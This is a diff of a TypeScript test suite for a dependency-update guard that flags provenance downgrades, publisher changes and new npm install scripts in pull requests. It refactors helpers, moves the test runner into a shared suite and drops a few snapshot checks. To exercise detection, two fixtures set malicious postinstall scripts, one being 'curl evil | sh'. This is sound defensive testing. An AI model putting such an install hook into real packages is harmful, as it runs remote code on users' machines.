@@ -18,6 +18,7 @@ import { evaluateLockChange } from './deps-guard/npm-rules.ts'
 import { evaluatePr } from './deps-guard/pr.ts'
 import { createNpmRegistry, type FetchFn } from './deps-guard/registry.ts'
 import type { ReasonCode, Verdict } from './deps-guard/types.ts'
+import { createSuite } from './lib/self-test.ts'
 
 const ROOT = join(import.meta.dirname, '../..')
 const FIX = join(import.meta.dirname, 'deps-guard/fixtures')
@@ -50,11 +51,10 @@ const baseAttestations = JSON.parse(
   readFileSync(join(FIX, 'attestations.json'), 'utf8'),
 ) as Attestations
 const advisoryFixture = readFileSync(join(FIX, 'advisories-hono-4.13.3.json'), 'utf8')
-const clone = <T>(v: T): T => structuredClone(v)
 
 /** A recorded attestation whose SLSA predicate names another source repository. */
 function attestationFrom(key: string, repository: string): Attestations {
-  const att = clone(baseAttestations)
+  const att = structuredClone(baseAttestations)
   const env = att[key]?.attestations[0]?.bundle.dsseEnvelope
   assert.ok(env, `no recorded attestation for ${key}`)
   const statement = JSON.parse(Buffer.from(env.payload, 'base64').toString('utf8'))
@@ -149,7 +149,7 @@ test('TOO_YOUNG: a version younger than the cooldown is withheld', async () => {
 })
 
 test('PROVENANCE_DOWNGRADE: previous version attested, new one is not', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   delete p.hono?.versions['4.13.12'].dist.attestations
   const v = await npmVerdict([['hono', '4.13.9']], [['hono', '4.13.12']], { packuments: p })
   assert.deepEqual(codes(v), ['PROVENANCE_DOWNGRADE'])
@@ -218,7 +218,7 @@ test('PUBLISHER_CHANGE: attestation unavailable (404 or registry down) fails clo
 })
 
 test('PUBLISHER_CHANGE: previous source repository cannot be resolved', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   delete p.tinybench.repository
   delete p.tinybench.versions['2.9.0'].repository
   const v = await npmVerdict([['tinybench', '2.9.0']], [['tinybench', '6.1.4']], { packuments: p })
@@ -235,7 +235,7 @@ test('PUBLISHER_CHANGE: repository spellings (scp-style, ssh://, shorthand, bare
     'ssh://git@github.com/tinylibs/tinybench/',
     'github:tinylibs/tinybench',
   ]) {
-    const p = clone(basePackuments)
+    const p = structuredClone(basePackuments)
     p.tinybench.versions['2.9.0'].repository = { url: spelling }
     const v = await npmVerdict([['tinybench', '2.9.0']], [['tinybench', '6.1.4']], {
       packuments: p,
@@ -245,7 +245,7 @@ test('PUBLISHER_CHANGE: repository spellings (scp-style, ssh://, shorthand, bare
 })
 
 test('PUBLISHER_CHANGE: a previous version that was attested is compared with ITS attestation, not the repository field', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   p.hono.versions['4.13.9']._npmUser.name = 'someone-else'
   const same = await npmVerdict([['hono', '4.13.9']], [['hono', '4.13.12']], { packuments: p })
   assert.equal(same.verdict, 'PASS')
@@ -262,7 +262,7 @@ test('PUBLISHER_CHANGE: a previous version that was attested is compared with IT
 })
 
 test('PUBLISHER_CHANGE: same _npmUser name but a different trusted-publisher OIDC config is judged by provenance too', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   p.hono.versions['4.13.9']._npmUser.trustedPublisher = { oidcConfigId: 'oidc:old' }
   p.hono.versions['4.13.12']._npmUser.trustedPublisher = { oidcConfigId: 'oidc:new' }
   const same = await npmVerdict([['hono', '4.13.9']], [['hono', '4.13.12']], { packuments: p })
@@ -276,7 +276,7 @@ test('PUBLISHER_CHANGE: same _npmUser name but a different trusted-publisher OID
 })
 
 test('PROVENANCE_DOWNGRADE alongside a publisher change reports both', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   p.hono.versions['4.13.9']._npmUser.name = 'someone-else'
   delete p.hono.versions['4.13.12'].dist.attestations
   const v = await npmVerdict([['hono', '4.13.9']], [['hono', '4.13.12']], { packuments: p })
@@ -284,7 +284,7 @@ test('PROVENANCE_DOWNGRADE alongside a publisher change reports both', async () 
 })
 
 test('NEW_INSTALL_SCRIPT: a postinstall the previous version did not have', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   p.hono.versions['4.13.12'].scripts = { postinstall: 'node steal.js' }
   const v = await npmVerdict([['hono', '4.13.9']], [['hono', '4.13.12']], { packuments: p })
   assert.deepEqual(codes(v), ['NEW_INSTALL_SCRIPT'])
@@ -295,7 +295,7 @@ test('NEW_INSTALL_SCRIPT: a postinstall the previous version did not have', asyn
 })
 
 test('NEW_INSTALL_SCRIPT: a changed install command also counts', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   p.esbuild.versions['0.28.1'].scripts = { postinstall: 'node install.js && curl evil | sh' }
   const v = await npmVerdict([['esbuild', '0.28.0']], [['esbuild', '0.28.1']], { packuments: p })
   assert.deepEqual(codes(v), ['NEW_INSTALL_SCRIPT'])
@@ -390,19 +390,19 @@ test('METADATA_UNAVAILABLE: the previous version is unknown, so nothing can be c
 })
 
 test('METADATA_UNAVAILABLE: no publish time in the packument', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   delete p.hono.time['4.13.12']
   const v = await npmVerdict([['hono', '4.13.9']], [['hono', '4.13.12']], { packuments: p })
   assert.deepEqual(codes(v), ['METADATA_UNAVAILABLE'])
 })
 
 test('REGENERATE_TYPES: any wrangler change is withheld with the instruction for every Worker App', async () => {
-  const p = clone(basePackuments)
+  const p = structuredClone(basePackuments)
   p.wrangler = {
     time: { '4.141.0': '2026-08-01T00:00:00Z', '4.147.0': '2026-09-01T00:00:00Z' },
     versions: {
-      '4.141.0': clone(p.hono.versions['4.13.9']),
-      '4.147.0': clone(p.hono.versions['4.13.12']),
+      '4.141.0': structuredClone(p.hono.versions['4.13.9']),
+      '4.147.0': structuredClone(p.hono.versions['4.13.12']),
     },
   }
   const v = await npmVerdict([['wrangler', '4.141.0']], [['wrangler', '4.147.0']], {
@@ -613,7 +613,6 @@ type PrOptions = {
   head?: LockRow[]
   message?: string
   actualHead?: string
-  actualBase?: string
   laterHead?: string
   laterBase?: string
   refSha?: string
@@ -696,7 +695,7 @@ function prFixtureApi(opts: PrOptions) {
         number: 7,
         state: 'open',
         user: { id: 49699333, login: opts.author ?? 'dependabot[bot]' },
-        base: { sha: opts.actualBase ?? BASE, ref: 'main', repo: { id: 1 } },
+        base: { sha: BASE, ref: 'main', repo: { id: 1 } },
         head: { sha: opts.actualHead ?? HEAD },
       },
     },
@@ -786,6 +785,7 @@ test('PR: a Dependabot-only bun.lock bump passes end to end (merge base read thr
 })
 
 test('manifest ownership follows paths, not shared dependency names or the shared lock', async () => {
+  // The GitHub fixture exposes no repository metadata or remote policy: the policy port decides.
   for (const path of ['apps/product-web/package.json', 'apps/example-api-extra/package.json']) {
     const product = await prVerdict({ product: true, files: [path, 'bun.lock'] })
     assert.equal(product.verdict, 'PASS')
@@ -802,15 +802,6 @@ test('manifest ownership follows paths, not shared dependency names or the share
     const kit = await prVerdict({ files: [path, 'bun.lock'] })
     assert.equal(kit.verdict, 'PASS')
   }
-})
-
-test('ownership uses the trusted policy port without repository metadata or live default-branch policy reads', async () => {
-  // The GitHub fixture deliberately exposes neither repository metadata nor a remote policy.
-  const verdict = await prVerdict({
-    product: true,
-    files: ['apps/product-web/package.json', 'bun.lock'],
-  })
-  assert.equal(verdict.verdict, 'PASS')
 })
 
 test('protected workflow pins withhold in Product while Product and Kit pins remain eligible', async () => {
@@ -910,10 +901,8 @@ test('UNEXPECTED_FILE: a source file in the PR, or a PR with nothing the guard c
   assert.deepEqual(codes(none), ['UNEXPECTED_FILE'])
 })
 
-test('immutable snapshots reject moved head or base before evaluating either direction', async () => {
-  await assert.rejects(() => prVerdict({ laterHead: 'd'.repeat(40) }), /snapshot/)
+test('immutable snapshots reject a moved base before evaluating either direction', async () => {
   await assert.rejects(() => prVerdict({ laterBase: 'd'.repeat(40) }), /base ref/)
-  await assert.rejects(() => prVerdict({ actualHead: 'd'.repeat(40) }), /snapshot/)
   await assert.rejects(() => prVerdict({ refSha: 'd'.repeat(40) }), /base ref/)
 })
 test('eligible metadata and ineligible metadata both refuse a moved head in either read order', async () => {
@@ -1067,19 +1056,6 @@ test("package.json declares trustedDependencies (omitting it silently re-enables
   assert.ok(Array.isArray(pkg.trustedDependencies))
 })
 
-let failed = 0
-for (const [name, fn] of cases) {
-  try {
-    await fn()
-    console.log(`PASS: ${name}`)
-  } catch (e) {
-    failed++
-    console.error(`FAIL: ${name}\n${(e as Error).stack}`)
-  }
-}
-console.log(
-  failed === 0
-    ? `test-deps-guard: OK (${cases.length} cases)`
-    : `test-deps-guard: ${failed}/${cases.length} FAILED`,
-)
-process.exit(failed === 0 ? 0 : 1)
+const suite = createSuite('test-deps-guard')
+for (const [name, fn] of cases) await suite.test(name, fn)
+await suite.finish()
